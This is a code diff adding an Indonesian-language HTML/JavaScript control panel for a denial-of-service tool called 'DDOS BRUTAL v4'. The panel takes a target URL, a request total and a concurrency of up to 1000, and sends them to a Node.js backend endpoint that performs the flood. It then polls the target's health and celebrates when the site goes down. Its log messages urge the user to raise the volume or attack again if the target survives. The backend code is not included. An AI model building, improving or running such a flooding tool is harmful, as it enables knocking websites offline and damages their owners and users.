@@ -1,0 +1,253 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>💀 DDOS BRUTAL v4 (Node.js Backend)</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI',sans-serif; }
+  body {
+    min-height:100vh;
+    background:linear-gradient(135deg,#0f0c29,#302b63,#24243e);
+    color:#fff; padding:20px;
+  }
+  .wrap { max-width:900px; margin:0 auto; }
+  h1 {
+    text-align:center; font-size:24px; margin-bottom:6px;
+    background:linear-gradient(90deg,#ff416c,#ff4b2b,#f093fb);
+    -webkit-background-clip:text; -webkit-text-fill-color:transparent;
+  }
+  .sub { text-align:center; color:#aaa; font-size:12px; margin-bottom:20px; }
+
+  .card {
+    background:rgba(255,255,255,0.07);
+    backdrop-filter:blur(15px);
+    border:1px solid rgba(255,255,255,0.15);
+    border-radius:18px; padding:24px;
+  }
+  label { display:block; font-size:12px; margin:10px 0 6px; color:#c0c0ff; font-weight:bold; }
+  input, select {
+    width:100%; padding:11px; border-radius:10px;
+    border:1px solid rgba(255,255,255,0.2);
+    background:rgba(0,0,0,0.3); color:#fff; font-size:13px; outline:none;
+  }
+  input:focus, select:focus { border-color:#4facfe; box-shadow:0 0 10px rgba(79,172,254,0.5); }
+  .row { display:flex; gap:10px; }
+  .row > div { flex:1; }
+
+  button {
+    padding:14px 20px; border:none; border-radius:10px; cursor:pointer;
+    font-size:14px; font-weight:bold; color:#fff; transition:0.3s;
+  }
+  .btn-start { background:linear-gradient(135deg,#ff416c,#ff4b2b); flex:2; }
+  .btn-stop  { background:linear-gradient(135deg,#333,#111); flex:1; }
+  button:hover { transform:translateY(-2px); box-shadow:0 6px 20px rgba(0,0,0,0.4); }
+  button:disabled { opacity:0.5; cursor:not-allowed; transform:none; }
+  .btn-row { display:flex; gap:10px; margin-top:16px; }
+
+  .stats {
+    display:grid; grid-template-columns:repeat(4,1fr); gap:8px; margin-top:14px;
+  }
+  .stat {
+    background:rgba(0,0,0,0.4); padding:14px; border-radius:10px; text-align:center;
+  }
+  .stat .num { font-size:22px; font-weight:bold; color:#4facfe; }
+  .stat.success .num { color:#25D366; }
+  .stat.danger .num { color:#ff416c; }
+  .stat .lbl { font-size:10px; color:#aaa; margin-top:4px; letter-spacing:1px; }
+
+  .log-box {
+    margin-top:14px; max-height:240px; overflow-y:auto;
+    background:rgba(0,0,0,0.5); border-radius:8px; padding:10px;
+    font-family:'Courier New',monospace; font-size:11px; line-height:1.6;
+  }
+  .log-ok   { color:#25D366; }
+  .log-fail { color:#ff416c; }
+  .log-info { color:#ffd166; }
+  .log-head { color:#4facfe; font-weight:bold; }
+
+  .status-target {
+    margin-top:12px; padding:14px; border-radius:12px;
+    background:rgba(0,0,0,0.5); text-align:center;
+    border:2px solid #4facfe; transition:0.3s;
+  }
+  .status-target.DOWN { border-color:#ff416c; background:rgba(255,65,108,0.15); }
+  .status-target.UP   { border-color:#25D366; background:rgba(37,211,102,0.15); }
+  .status-target .label { font-size:11px; color:#aaa; letter-spacing:1px; }
+  .status-target .value { font-size:20px; font-weight:bold; margin-top:4px; }
+
+  .warn {
+    margin-top:14px; padding:12px; font-size:11px;
+    background:rgba(79,172,254,0.15); border-left:3px solid #4facfe;
+    border-radius:6px; color:#b3e5fc; line-height:1.7;
+  }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>💀 DDOS BRUTAL v4</h1>
+  <p class="sub">Node.js Backend Engine — 1000+ Worker Paralel</p>
+
+  <div class="card">
+    <label>🌐 URL Target</label>
+    <input type="url" id="ddosUrl" value="https://example.com" placeholder="https://example.com">
+
+    <div class="row">
+      <div>
+        <label>🔢 Total Request</label>
+        <input type="number" id="ddosTotal" value="10000" min="1" max="1000000">
+      </div>
+      <div>
+        <label>⚡ Concurrency (max 1000)</label>
+        <input type="number" id="ddosConc" value="500" min="1" max="1000">
+      </div>
+    </div>
+
+    <label>🎯 Metode</label>
+    <select id="ddosMethod">
+      <option value="GET" selected>GET</option>
+      <option value="POST">POST</option>
+      <option value="HEAD">HEAD</option>
+    </select>
+
+    <div class="btn-row">
+      <button class="btn-start" id="btnStart" onclick="startDdos()">🚀 MULAI SERANGAN</button>
+      <button class="btn-stop" id="btnStop" onclick="stopDdos()" disabled>⏹️ STOP</button>
+    </div>
+
+    <div class="status-target" id="statusTarget">
+      <div class="label">STATUS TARGET</div>
+      <div class="value" id="statusValue">⚪ IDLE</div>
+    </div>
+
+    <div class="stats">
+      <div class="stat success"><div class="num" id="statOk">0</div><div class="lbl">OK</div></div>
+      <div class="stat danger"><div class="num" id="statFail">0</div><div class="lbl">FAIL</div></div>
+      <div class="stat"><div class="num" id="statSent">0</div><div class="lbl">SENT</div></div>
+      <div class="stat"><div class="num" id="statSpeed">0</div><div class="lbl">RPS</div></div>
+    </div>
+
+    <div class="log-box" id="ddosLog"></div>
+
+    <div class="warn">
+      🔥 <b>Server bakal nembak target 10.000x lebih cepat dari browser.</b>
+      <br>Kalau website target kecil → <b>DOWN dalam 5–30 detik</b> setelah klik MULAI.
+    </div>
+  </div>
+</div>
+
+<script>
+let running = false;
+
+function log(msg, type='info') {
+  const lb = document.getElementById('ddosLog');
+  const div = document.createElement('div');
+  div.className = 'log-' + type;
+  div.textContent = `[${new Date().toLocaleTimeString()}] ${msg}`;
+  lb.prepend(div);
+  while (lb.children.length > 300) lb.removeChild(lb.lastChild);
+}
+
+async function startDdos() {
+  const url   = document.getElementById('ddosUrl').value.trim();
+  const total = parseInt(document.getElementById('ddosTotal').value) || 10000;
+  const conc  = parseInt(document.getElementById('ddosConc').value)  || 500;
+  const method= document.getElementById('ddosMethod').value;
+
+  if (!url) return alert('URL wajib diisi!');
+
+  running = true;
+  document.getElementById('btnStart').disabled = true;
+  document.getElementById('btnStop').disabled = false;
+  document.getElementById('ddosLog').innerHTML = '';
+
+  log(`🚀 Serangan via backend → ${url}`, 'head');
+  log(`Total: ${total} | Conc: ${conc} | Method: ${method}`, 'info');
+  log(`⏳ Backend memproses (bisa makan 10-60 detik)...`, 'info');
+
+  document.getElementById('statusValue').textContent = '🟡 ATTACKING...';
+
+  // Polling health tiap 3 detik
+  const healthTimer = setInterval(async () => {
+    if (!running) return;
+    try {
+      const h = await fetch('/api/health', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ url })
+      }).then(r => r.json());
+
+      const el = document.getElementById('statusTarget');
+      const val = document.getElementById('statusValue');
+      el.classList.remove('UP','DOWN');
+      if (h.up) {
+        el.classList.add('UP');
+        val.textContent = `🟢 UP — ${h.ms}ms (masih hidup)`;
+      } else {
+        el.classList.add('DOWN');
+        val.textContent = `🔴 DOWN! — ${h.error}`;
+        log(`🚨 TARGET DOWN TERDETEKSI!`, 'fail');
+      }
+    } catch(e) {}
+  }, 3000);
+
+  try {
+    // Kirim ke backend
+    const res = await fetch('/api/ddos', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ url, total, concurrency: conc, method })
+    }).then(r => r.json());
+
+    clearInterval(healthTimer);
+
+    if (res.success) {
+      document.getElementById('statOk').textContent   = res.ok;
+      document.getElementById('statFail').textContent = res.fail;
+      document.getElementById('statSent').textContent = res.total;
+      document.getElementById('statSpeed').textContent = res.rps;
+
+      log(`🏁 SELESAI! ${res.total} request | OK ${res.ok} | FAIL ${res.fail}`, 'head');
+      log(`⚡ RPS: ${res.rps} | Durasi: ${res.elapsed}s`, 'ok');
+
+      // Cek health akhir
+      const h = await fetch('/api/health', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ url })
+      }).then(r => r.json());
+
+      const el = document.getElementById('statusTarget');
+      const val = document.getElementById('statusValue');
+      el.classList.remove('UP','DOWN');
+      if (h.up) {
+        el.classList.add('UP');
+        val.textContent = `🟢 UP — ${h.ms}ms`;
+        log(`⚠️ Target selamat — tambah total/conc atau serang lagi`, 'info');
+      } else {
+        el.classList.add('DOWN');
+        val.textContent = `🔴 DOWN! — ${h.error}`;
+        log(`✅ TARGET DOWN! Website error/tidak respon ✅`, 'ok');
+      }
+    } else {
+      log(`❌ Error: ${res.error}`, 'fail');
+    }
+  } catch (e) {
+    clearInterval(healthTimer);
+    log(`❌ Gagal hubungi backend: ${e.message}`, 'fail');
+  }
+
+  running = false;
+  document.getElementById('btnStart').disabled = false;
+  document.getElementById('btnStop').disabled = true;
+}
+
+function stopDdos() {
+  running = false;
+  document.getElementById('btnStart').disabled = false;
+  document.getElementById('btnStop').disabled = true;
+  log('⏹️ Dihentikan', 'fail');
+}
+</script>
+</body>
+</html>
